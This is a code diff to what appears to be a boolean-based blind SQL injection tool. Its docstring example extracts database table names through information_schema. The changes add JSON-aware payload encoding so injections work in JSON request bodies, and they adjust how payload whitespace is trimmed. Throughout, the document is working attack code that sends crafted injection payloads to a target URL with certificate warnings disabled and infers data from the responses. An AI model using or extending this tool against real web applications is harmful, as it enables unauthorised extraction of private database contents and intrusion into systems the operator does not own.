@@ -14,7 +14,7 @@ Examples:
           --expr "(SELECT group_concat(table_name) FROM information_schema.tables WHERE table_schema=database())"
 * marks the injection point; string -> --prefix ' , numeric -> --prefix ' '.
 """
-import requests, re, sys, argparse, html
+import requests, re, sys, argparse, html, json
 from urllib.parse import quote
 try: requests.packages.urllib3.disable_warnings()
 except Exception: pass
@@ -36,12 +36,18 @@ def headers_from(args):
     if args.cookie: h["Cookie"] = args.cookie
     return h
 
+def body_encode(data, payload):
+    """URL-encode for form bodies; JSON-escape when the body is JSON."""
+    if data.lstrip()[:1] in ("{", "["):
+        return json.dumps(payload)[1:-1]
+    return quote(payload, safe="")
+
 def send(args, payload):
     url, data, params = args.url, args.data, None
     if "*" in url:
         url = url.replace("*", quote(payload, safe=""))
     elif data and "*" in data:
-        data = data.replace("*", quote(payload, safe=""))
+        data = data.replace("*", body_encode(data, payload))
     elif data:
         data = re.sub(r'((^|&)' + re.escape(args.param) + r'=)[^&]*',
                       lambda m: m.group(1) + quote(payload, safe=""), data)
@@ -55,7 +61,7 @@ def send(args, payload):
     return html.unescape(r.text)
 
 def is_true(args, cond):
-    payload = " ".join(x for x in [args.prefix, args.op, "(" + cond + ")", args.suffix] if x).strip()
+    payload = " ".join(x for x in [args.prefix, args.op, "(" + cond + ")", args.suffix] if x).rstrip()
     body = send(args, payload)
     if args.true_mark is not None:
         return args.true_mark in body            # TRUE if the true-mark is present
